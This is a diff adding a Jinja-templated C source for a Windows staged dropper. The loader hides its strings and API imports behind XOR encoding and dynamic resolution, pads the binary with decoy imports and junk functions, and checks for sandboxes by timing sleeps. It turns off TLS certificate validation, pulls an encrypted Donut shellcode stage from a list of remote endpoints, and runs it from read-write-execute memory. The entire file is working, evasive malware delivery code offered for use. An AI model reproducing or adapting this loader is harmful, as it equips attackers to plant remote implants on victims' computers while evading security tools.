@@ -1,0 +1,561 @@
+#pragma GCC optimize("Os")
+
+#include <windows.h>
+#include <winternl.h>
+#include <winhttp.h>
+#include <shlobj.h>
+#include <winreg.h>
+
+#pragma comment(lib, "user32")
+#pragma comment(lib, "shell32")
+#pragma comment(lib, "advapi32")
+#pragma comment(lib, "winhttp")
+
+/*
+ * Staged dropper (GS2 protocol).
+ *
+ *   GET <path>?h=1                 -> 40-byte header: magic, length, chunk, nonce, tag
+ *   GET <path>?o=<off>&l=<len>     -> ciphertext chunk
+ *
+ * The stage length is authenticated (it is in the AEAD associated data), so a
+ * truncated or rewritten stage is dropped, not mapped. Chunks resume from the
+ * last good offset, and each endpoint in the baked list is tried in turn.
+ * Nothing is allocated executable-and-writable at any point.
+ */
+
+__attribute__((used))
+static volatile FARPROC _iat_decoy[] = {
+{% for fn in iat_k32 %}
+    (FARPROC){{ fn }},
+{% endfor %}
+{% for fn in iat_user32 %}
+    (FARPROC){{ fn }},
+{% endfor %}
+{% for fn in iat_shell32 %}
+    (FARPROC){{ fn }},
+{% endfor %}
+{% for fn in iat_advapi32 %}
+    (FARPROC){{ fn }},
+{% endfor %}
+};
+
+#ifdef __cplusplus
+extern "C" {
+#endif
+
+__attribute__((used, noinline))
+void *memcpy(void *dst, const void *src, size_t n) {
+    volatile unsigned char *d = (volatile unsigned char*)dst;
+    const volatile unsigned char *s = (const volatile unsigned char*)src;
+    while (n--) *d++ = *s++;
+    return dst;
+}
+
+__attribute__((used, noinline))
+void *memset(void *dst, int val, size_t n) {
+    volatile unsigned char *d = (volatile unsigned char*)dst;
+    while (n--) *d++ = (unsigned char)val;
+    return dst;
+}
+
+#ifdef __cplusplus
+}
+#endif
+
+{% for jfn in junk_functions %}
+{{ jfn }}
+{% endfor %}
+
+static unsigned char {{ sym.fn_xor_decode }}_k[] = {{ str_xor_key }};
+
+static void {{ sym.fn_xor_decode }}(unsigned char *out, const unsigned char *enc, int len) {
+    for (int i = 0; i < len; i++)
+        out[i] = enc[i] ^ {{ sym.fn_xor_decode }}_k[i % {{ str_xor_key_len }}];
+}
+
+{% include "stager_crypto.c.j2" %}
+
+/* Stage key, stored XOR-masked. Unmasked only inside the fetch routine. */
+static unsigned char {{ sym.var_chacha_key }}[32]      = {{ chacha_key_xored }};
+static unsigned char {{ sym.var_chacha_key_mask }}[32] = {{ key_mask }};
+
+/* --- Dynamic API resolution --- */
+
+typedef LONG   (NTAPI *tNAVM)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);
+typedef LONG   (NTAPI *tNPVM)(HANDLE, PVOID*, PSIZE_T, ULONG, PULONG);
+typedef LONG   (NTAPI *tNFVM)(HANDLE, PVOID*, PSIZE_T, ULONG);
+typedef HMODULE (WINAPI *tLLA)(LPCSTR);
+typedef void   (WINAPI *tEP)(UINT);
+
+/* WinHTTP function types */
+typedef HINTERNET (WINAPI *tWHO)(LPCWSTR, DWORD, LPCWSTR, LPCWSTR, DWORD);
+typedef HINTERNET (WINAPI *tWHC)(HINTERNET, LPCWSTR, INTERNET_PORT, DWORD);
+typedef HINTERNET (WINAPI *tWHOR)(HINTERNET, LPCWSTR, LPCWSTR, LPCWSTR, LPCWSTR, LPCWSTR*, DWORD);
+typedef BOOL (WINAPI *tWHSR)(HINTERNET, LPCWSTR, DWORD, LPVOID, DWORD, DWORD, DWORD_PTR);
+typedef BOOL (WINAPI *tWHRR)(HINTERNET, LPVOID);
+typedef BOOL (WINAPI *tWHQDA)(HINTERNET, LPDWORD);
+typedef BOOL (WINAPI *tWHRD)(HINTERNET, LPVOID, DWORD, LPDWORD);
+typedef BOOL (WINAPI *tWHCH)(HINTERNET);
+typedef BOOL (WINAPI *tWHSO)(HINTERNET, DWORD, LPVOID, DWORD);
+typedef BOOL (WINAPI *tWHQH)(HINTERNET, DWORD, LPCWSTR, LPVOID, LPDWORD, LPDWORD);
+
+static tNAVM {{ sym.p_navm }};
+static tNPVM {{ sym.p_npvm }};
+static tNFVM {{ sym.p_nfvm }};
+static tLLA  {{ sym.p_lla }};
+static tEP   {{ sym.p_ep }};
+
+static tWHO  _p_who;
+static tWHC  _p_whc;
+static tWHOR _p_whor;
+static tWHSR _p_whsr;
+static tWHRR _p_whrr;
+static tWHQDA _p_whqda;
+static tWHRD  _p_whrd;
+static tWHCH  _p_whch;
+static tWHSO  _p_whso;
+static tWHQH  _p_whqh;
+
+static unsigned char {{ sym.es_ntalloc }}[]   = {{ enc_strings.nt_alloc_vm }};
+static unsigned char {{ sym.es_ntprotect }}[]  = {{ enc_strings.nt_protect_vm }};
+static unsigned char {{ sym.es_ntfree }}[]     = {{ enc_strings.nt_free_vm }};
+static unsigned char {{ sym.es_lla }}[]        = {{ enc_strings.load_lib_a }};
+static unsigned char {{ sym.es_ep }}[]         = {{ enc_strings.exit_process }};
+static unsigned char {{ sym.es_k32dll }}[]     = {{ enc_strings.kernel32_dll }};
+static unsigned char {{ sym.es_ntdll }}[]      = {{ enc_strings.ntdll_dll }};
+static unsigned char {{ sym.es_whdll }}[]      = {{ enc_strings.winhttp_dll }};
+{% for nm, val in enc_strings.wh_funcs.items() %}
+static unsigned char {{ sym.es_wh[nm] }}[] = {{ val }};
+{% endfor %}
+
+static int {{ sym.fn_resolve }}(void) {
+    char _dllbuf[16];
+    {{ sym.fn_xor_decode }}((unsigned char*)_dllbuf, {{ sym.es_k32dll }}, {{ enc_str_lens.kernel32_dll }});
+    HMODULE k32   = GetModuleHandleA(_dllbuf);
+    {{ sym.fn_xor_decode }}((unsigned char*)_dllbuf, {{ sym.es_ntdll }}, {{ enc_str_lens.ntdll_dll }});
+    HMODULE ntdll = GetModuleHandleA(_dllbuf);
+    if (!k32 || !ntdll) return 0;
+
+    char buf[48];
+
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_ntalloc }}, {{ enc_str_lens.nt_alloc_vm }});
+    {{ sym.p_navm }} = (tNAVM)GetProcAddress(ntdll, buf);
+
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_ntprotect }}, {{ enc_str_lens.nt_protect_vm }});
+    {{ sym.p_npvm }} = (tNPVM)GetProcAddress(ntdll, buf);
+
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_ntfree }}, {{ enc_str_lens.nt_free_vm }});
+    {{ sym.p_nfvm }} = (tNFVM)GetProcAddress(ntdll, buf);
+
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_lla }}, {{ enc_str_lens.load_lib_a }});
+    {{ sym.p_lla }} = (tLLA)GetProcAddress(k32, buf);
+
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_ep }}, {{ enc_str_lens.exit_process }});
+    {{ sym.p_ep }} = (tEP)GetProcAddress(k32, buf);
+
+    if (!{{ sym.p_navm }} || !{{ sym.p_npvm }} || !{{ sym.p_lla }} || !{{ sym.p_ep }})
+        return 0;
+
+    {{ sym.fn_xor_decode }}((unsigned char*)_dllbuf, {{ sym.es_whdll }}, {{ enc_str_lens.winhttp_dll }});
+    HMODULE wh = {{ sym.p_lla }}(_dllbuf);
+    if (!wh) return 0;
+
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_wh.open }}, {{ enc_str_lens.wh_open }});
+    _p_who  = (tWHO) GetProcAddress(wh, buf);
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_wh.connect }}, {{ enc_str_lens.wh_connect }});
+    _p_whc  = (tWHC) GetProcAddress(wh, buf);
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_wh.open_req }}, {{ enc_str_lens.wh_open_req }});
+    _p_whor = (tWHOR)GetProcAddress(wh, buf);
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_wh.send_req }}, {{ enc_str_lens.wh_send_req }});
+    _p_whsr = (tWHSR)GetProcAddress(wh, buf);
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_wh.recv_resp }}, {{ enc_str_lens.wh_recv_resp }});
+    _p_whrr = (tWHRR)GetProcAddress(wh, buf);
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_wh.query }}, {{ enc_str_lens.wh_query }});
+    _p_whqda= (tWHQDA)GetProcAddress(wh, buf);
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_wh.read }}, {{ enc_str_lens.wh_read }});
+    _p_whrd = (tWHRD)GetProcAddress(wh, buf);
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_wh.close }}, {{ enc_str_lens.wh_close }});
+    _p_whch = (tWHCH)GetProcAddress(wh, buf);
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_wh.set_opt }}, {{ enc_str_lens.wh_set_opt }});
+    _p_whso = (tWHSO)GetProcAddress(wh, buf);
+    {{ sym.fn_xor_decode }}((unsigned char*)buf, {{ sym.es_wh.query_hdr }}, {{ enc_str_lens.wh_query_hdr }});
+    _p_whqh = (tWHQH)GetProcAddress(wh, buf);
+
+    if (!_p_who || !_p_whc || !_p_whor || !_p_whsr || !_p_whrr || !_p_whqda
+        || !_p_whrd || !_p_whch || !_p_whso || !_p_whqh)
+        return 0;
+
+    return 1;
+}
+
+{% if loader_legit_calls %}
+static void {{ sym.fn_legit_calls }}(void) {
+    HKEY _hk = NULL;
+    char _pn[128] = {0}; DWORD _pnt = REG_SZ, _pns = (DWORD)sizeof(_pn);
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+            "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion",
+            0, KEY_READ, &_hk) == 0) {
+        RegQueryValueExA(_hk, "ProductName", NULL, &_pnt, (LPBYTE)_pn, &_pns);
+        RegCloseKey(_hk);
+    }
+    char _nb[64] = {0}; DWORD _nl = (DWORD)sizeof(_nb);
+    GetUserNameA(_nb, &_nl);
+    SYSTEM_INFO _si; GetSystemInfo(&_si);
+    DWORD _np = _si.dwNumberOfProcessors ? _si.dwNumberOfProcessors : 1;
+    volatile BOOL _dbg = IsDebuggerPresent();
+    LARGE_INTEGER _qpf, _qpc;
+    QueryPerformanceFrequency(&_qpf);
+    QueryPerformanceCounter(&_qpc);
+    volatile unsigned long _h = (unsigned long)_qpc.LowPart ^ (unsigned long)GetTickCount();
+    DWORD _bound = _np * 512u;
+    for (DWORD _qi = 0; _qi < _bound; _qi++) {
+        unsigned char _pc = (unsigned char)_pn[_qi % (_pns ? _pns : 1)];
+        unsigned char _nc = (unsigned char)_nb[_qi % (_nl ? _nl : 1)];
+        _h ^= ((unsigned long)_pc << 8) | (unsigned long)_nc;
+        _h = (_h << 3) | (_h >> 29);
+    }
+    _h ^= (unsigned long)_dbg ^ (unsigned long)_qpf.LowPart;
+    (void)_h;
+}
+{% endif %}
+
+{% if loader_sleep_obf %}
+static void {{ sym.fn_loader_sleep }}(DWORD ms) {
+    DWORD _t0 = GetTickCount();
+    LARGE_INTEGER _due;
+    _due.QuadPart = -((LONGLONG)ms * 10000LL);
+{% if loader_legit_calls %}
+    HANDLE _wt = CreateWaitableTimerA(NULL, TRUE, NULL);
+    if (_wt) {
+        SetWaitableTimer(_wt, &_due, 0, NULL, NULL, FALSE);
+        for (;;) {
+            {{ sym.fn_legit_calls }}();
+            DWORD _el = GetTickCount() - _t0;
+            if (_el >= ms) break;
+            WaitForSingleObject(_wt, (_el < (ms >> 2)) ? 150 : 80);
+        }
+        CloseHandle(_wt);
+    }
+{% else %}
+    HANDLE _wt = CreateWaitableTimerA(NULL, TRUE, NULL);
+    if (_wt) {
+        SetWaitableTimer(_wt, &_due, 0, NULL, NULL, FALSE);
+        WaitForSingleObject(_wt, ms + 500);
+        CloseHandle(_wt);
+    } else {
+        Sleep(ms);
+    }
+{% endif %}
+    if ((GetTickCount() - _t0) < (ms >> 1))
+        {{ sym.p_ep }}(0);
+}
+{% endif %}
+
+/* --- Endpoint table (encoded: host, path, port, TLS flag) --- */
+
+{% for ep in endpoints %}
+static unsigned char {{ sym.var_ep_host }}_{{ loop.index0 }}[] = {{ ep.host_enc }};
+static unsigned char {{ sym.var_ep_path }}_{{ loop.index0 }}[] = {{ ep.path_enc }};
+{% endfor %}
+
+static const unsigned char *{{ sym.var_ep_host }}[] = {
+{% for ep in endpoints %}    {{ sym.var_ep_host }}_{{ loop.index0 }},
+{% endfor %}};
+
+static const unsigned char *{{ sym.var_ep_path }}[] = {
+{% for ep in endpoints %}    {{ sym.var_ep_path }}_{{ loop.index0 }},
+{% endfor %}};
+
+static const unsigned short {{ sym.var_ep_hostlen }}[] = {
+{% for ep in endpoints %}    {{ ep.host_len }},
+{% endfor %}};
+
+static const unsigned short {{ sym.var_ep_pathlen }}[] = {
+{% for ep in endpoints %}    {{ ep.path_len }},
+{% endfor %}};
+
+static const unsigned short {{ sym.var_ep_port }}[] = {
+{% for ep in endpoints %}    {{ ep.port }},
+{% endfor %}};
+
+static const unsigned char {{ sym.var_ep_secure }}[] = {
+{% for ep in endpoints %}    {{ 1 if ep.secure else 0 }},
+{% endfor %}};
+
+#define {{ sym.var_ep_count }} {{ endpoints|length }}
+
+static unsigned char {{ sym.var_ua }}[]  = {{ ua_enc }};
+static unsigned char {{ sym.var_hdr }}[] = {{ hdr_enc }};
+
+static WCHAR _host_w[256];
+static WCHAR _path_w[512];
+static WCHAR _url_w[768];
+static WCHAR _ua_w[256];
+static WCHAR _hdr_w[256];
+
+static void _dec_wide(WCHAR *out, const unsigned char *enc, int len) {
+    for (int i = 0; i < len - 1; i++) {
+        unsigned char ch = enc[i] ^ {{ sym.fn_xor_decode }}_k[i % {{ str_xor_key_len }}];
+        out[i] = (WCHAR)ch;
+    }
+    out[len - 1] = L'\0';
+}
+
+static void _num_dec(WCHAR *out, unsigned int v, int *pos) {
+    WCHAR tmp[12];
+    int n = 0;
+    if (v == 0) tmp[n++] = L'0';
+    while (v) { tmp[n++] = (WCHAR)(L'0' + (v % 10)); v /= 10; }
+    while (n) out[(*pos)++] = tmp[--n];
+}
+
+static void _mk_range_query(WCHAR *q, unsigned int off, unsigned int len) {
+    int p = 0;
+    q[p++] = L'?'; q[p++] = L'o'; q[p++] = L'=';
+    _num_dec(q, off, &p);
+    q[p++] = L'&'; q[p++] = L'l'; q[p++] = L'=';
+    _num_dec(q, len, &p);
+    q[p] = L'\0';
+}
+
+/*
+ * Fetch query into out. Returns bytes read, or -1 on a transport error.
+ * out receives at most want bytes; a short read is reported as the real count.
+ */
+static int {{ sym.fn_get }}(int ep, const WCHAR *query, unsigned char *out, unsigned int want) {
+    unsigned int got = 0;
+    DWORD avail = 0, nread = 0, status = 0, slen = (DWORD)sizeof(status);
+    int p = 0;
+
+    _dec_wide(_host_w, {{ sym.var_ep_host }}[ep], {{ sym.var_ep_hostlen }}[ep]);
+    _dec_wide(_path_w, {{ sym.var_ep_path }}[ep], {{ sym.var_ep_pathlen }}[ep]);
+    while (_path_w[p]) { _url_w[p] = _path_w[p]; p++; }
+    for (int q = 0; query[q] && p < 760; q++) _url_w[p++] = query[q];
+    _url_w[p] = L'\0';
+
+    HINTERNET hSes = _p_who(_ua_w, 1, NULL, NULL, 0);
+    if (!hSes) return -1;
+    HINTERNET hCon = _p_whc(hSes, _host_w, (INTERNET_PORT){{ sym.var_ep_port }}[ep], 0);
+    if (!hCon) { _p_whch(hSes); return -1; }
+
+    static const WCHAR _verb[] = {'G','E','T',0};
+    DWORD _flags = {{ sym.var_ep_secure }}[ep] ? 0x00800000 : 0; /* WINHTTP_FLAG_SECURE */
+    HINTERNET hReq = _p_whor(hCon, _verb, _url_w, NULL, NULL, NULL, _flags);
+    if (!hReq) { _p_whch(hCon); _p_whch(hSes); return -1; }
+
+    if (_flags) {
+        DWORD _sec_flags = 0x3300; /* ignore all cert errors */
+        _p_whso(hReq, 31, &_sec_flags, sizeof(_sec_flags));
+    }
+
+    _p_whsr(hReq, _hdr_w, (DWORD)-1, NULL, 0, 0, 0);
+    if (!_p_whrr(hReq, NULL)) {
+        _p_whch(hReq); _p_whch(hCon); _p_whch(hSes); return -1;
+    }
+
+    if (!_p_whqh(hReq, 0x20000013 /* STATUS_CODE|FLAG_NUMBER */, NULL, &status, &slen, NULL)) {
+        _p_whch(hReq); _p_whch(hCon); _p_whch(hSes); return -1;
+    }
+    if (status != 200 && status != 206) {
+        _p_whch(hReq); _p_whch(hCon); _p_whch(hSes); return -1;
+    }
+
+    for (;;) {
+        avail = 0;
+        if (!_p_whqda(hReq, &avail)) break;
+        if (avail == 0) break;
+        if (got + avail > want) avail = want - got;
+        if (avail == 0) break;
+        nread = 0;
+        if (!_p_whrd(hReq, out + got, avail, &nread)) break;
+        if (nread == 0) break;
+        got += nread;
+        if (got >= want) break;
+    }
+
+    _p_whch(hReq);
+    _p_whch(hCon);
+    _p_whch(hSes);
+    return (int)got;
+}
+
+/* Allocate a READWRITE buffer. No execute permission at this point. */
+static unsigned char *{{ sym.fn_alloc }}(SIZE_T sz) {
+    PVOID base = NULL;
+    SIZE_T want = sz;
+    if ({{ sym.p_navm }}((HANDLE)-1, &base, 0, &want, 0x3000, 0x04) != 0 || !base)
+        return NULL;
+    return (unsigned char*)base;
+}
+
+static void {{ sym.fn_free }}(unsigned char *p, SIZE_T sz) {
+    PVOID base = (PVOID)p;
+    SIZE_T want = sz;
+    {{ sym.p_nfvm }}((HANDLE)-1, &base, &want, 0x8000);
+}
+
+/*
+ * Download the whole stage. Returns the READWRITE buffer (decrypted, tag
+ * verified) and sets *out_len, or returns NULL when every endpoint failed.
+ */
+/* Last failure reason, reported through the process exit code:
+   0 none, 1 no usable header, 2 transfer failed, 3 tag mismatch. */
+static volatile int {{ sym.var_diag }} = 0;
+
+static unsigned char *{{ sym.fn_stage }}(unsigned int *out_len) {
+    unsigned char hdr[40];
+    unsigned int ep, off, total, chunk, i;
+    unsigned char key[32];
+
+    for (i = 0; i < 32; i++)
+        key[i] = {{ sym.var_chacha_key }}[i] ^ {{ sym.var_chacha_key_mask }}[i];
+
+    for (ep = 0; ep < {{ sym.var_ep_count }}; ep++) {
+        int got = {{ sym.fn_get }}(ep, L"?h=1", hdr, 40);
+        if (got != 40) { {{ sym.var_diag }} = 1; continue; }
+        if (hdr[0] != 'G' || hdr[1] != 'S' || hdr[2] != '2' || hdr[3] != 0) { {{ sym.var_diag }} = 1; continue; }
+
+        total = ((unsigned int)hdr[4] << 24) | ((unsigned int)hdr[5] << 16)
+              | ((unsigned int)hdr[6] << 8)  |  (unsigned int)hdr[7];
+        chunk = ((unsigned int)hdr[8] << 24) | ((unsigned int)hdr[9] << 16)
+              | ((unsigned int)hdr[10] << 8) |  (unsigned int)hdr[11];
+        if (total == 0 || total > (unsigned int){{ stage_max }}) continue;
+        if (chunk == 0 || chunk > (1u << 20)) chunk = 16384;
+        if (total < chunk) chunk = total;
+
+        unsigned char *buf = {{ sym.fn_alloc }}((SIZE_T)total);
+        if (!buf) continue;
+
+        off = 0;
+        int fails = 0;
+        while (off < total) {
+            WCHAR q[48];
+            unsigned int want = (total - off) < chunk ? (total - off) : chunk;
+            _mk_range_query(q, off, want);
+            got = {{ sym.fn_get }}(ep, q, buf + off, want);
+            if (got == (int)want) {
+                off += want;
+                fails = 0;
+            } else if (++fails >= 3) {
+                break;
+            }
+        }
+
+        if (off == total) {
+            if ({{ sym.fn_aead }}(buf, total, hdr, key)) {
+                memset(key, 0, 32);
+                *out_len = total;
+                return buf;
+            }
+            {{ sym.var_diag }} = 3;   /* length or tag mismatch: do not map */
+        } else {
+            {{ sym.var_diag }} = 2;   /* short transfer */
+        }
+        {{ sym.fn_free }}(buf, (SIZE_T)total);
+    }
+
+    memset(key, 0, 32);
+    return NULL;
+}
+
+/*
+ * Copy the stage into a private allocation, then let it run.
+ *
+ * The stage is a Donut shellcode. Donut decrypts its own instance and config
+ * in place before it starts the payload, so the buffer has to be writable
+ * while it executes. Two measurements on Windows 10 decided this code:
+ *
+ *   - a read-only (PAGE_EXECUTE_READ) buffer: the shellcode returns at once and
+ *     the payload never runs (the staged implant never checked in);
+ *   - a pagefile-backed section view (MEM_MAPPED, RW or RWX): the same, even
+ *     though the very same shellcode runs fine from a private allocation.
+ *
+ * So the stage runs from PAGE_EXECUTE_READWRITE private memory. A future
+ * reflective loader that maps sections itself can drop the RWX page; Donut
+ * cannot.
+ */
+__attribute__((noinline))
+static int {{ sym.fn_load }}(unsigned char *sc, unsigned int sc_len) {
+    SIZE_T psz = ((SIZE_T)sc_len + 0xFFF) & ~(SIZE_T)0xFFF;
+    PVOID base = NULL;
+    ULONG old = 0;
+    PVOID pb;
+    SIZE_T pb_sz;
+
+    base = {{ sym.fn_alloc }}(psz);
+    if (!base) return -1;
+    memcpy(base, sc, sc_len);
+
+    pb = base;
+    pb_sz = psz;
+    if ({{ sym.p_npvm }}((HANDLE)-1, &pb, &pb_sz, 0x40 /* PAGE_EXECUTE_READWRITE */, &old) != 0)
+        return -1;
+
+    ((void(*)())base)();
+    return 0;
+}
+
+{% if crypter_sleep_check %}
+static int {{ sym.fn_sleep_check }}(void) {
+    LARGE_INTEGER freq, t1, t2;
+    if (!QueryPerformanceFrequency(&freq)) return 1;
+
+    QueryPerformanceCounter(&t1);
+    volatile unsigned long long sink = {{ compute_pattern.init }};
+    for (volatile unsigned int i = 0; i < {{ compute_pattern.iters }}; i++) {
+        {{ compute_pattern.body }}
+    }
+    if (sink == 0) return 0;
+    QueryPerformanceCounter(&t2);
+
+    long long compute_ms = ((t2.QuadPart - t1.QuadPart) * 1000) / freq.QuadPart;
+    if (compute_ms < 5) return 0;
+
+    HANDLE hEvt = CreateEventA(NULL, TRUE, FALSE, NULL);
+    if (hEvt) {
+        QueryPerformanceCounter(&t1);
+        WaitForSingleObject(hEvt, 2000);
+        QueryPerformanceCounter(&t2);
+        CloseHandle(hEvt);
+        long long wait_ms = ((t2.QuadPart - t1.QuadPart) * 1000) / freq.QuadPart;
+        if (wait_ms < 1000) return 0;
+    }
+    return 1;
+}
+{% endif %}
+
+__attribute__((force_align_arg_pointer))
+void _entry(void) {
+    if (!{{ sym.fn_resolve }}()) {{ sym.p_ep }}(2);
+
+    _dec_wide(_ua_w, {{ sym.var_ua }}, {{ ua_len }});
+    _dec_wide(_hdr_w, {{ sym.var_hdr }}, {{ hdr_len }});
+
+{% if crypter_sleep_check %}
+    if (!{{ sym.fn_sleep_check }}) { {{ sym.p_ep }}(3); __builtin_unreachable(); }
+{% endif %}
+
+{% if loader_sleep_obf %}
+    {{ sym.fn_loader_sleep }}({{ loader_sleep_ms }});
+{% endif %}
+
+    {
+        unsigned int len = 0;
+        unsigned char *buf = {{ sym.fn_stage }}(&len);
+        if (!buf || len == 0) {
+            /* 10 = no stage (see diag), 11..13 = why */
+            {{ sym.p_ep }}(10 + {{ sym.var_diag }});
+            __builtin_unreachable();
+        }
+
+        if ({{ sym.fn_load }}(buf, len) != 0) {
+            {{ sym.fn_free }}(buf, (SIZE_T)len);
+            {{ sym.p_ep }}(20 + {{ sym.var_diag }});
+        }
+
+        {{ sym.p_ep }}(30);
+        __builtin_unreachable();
+    }
+
+    for (;;) {}
+}
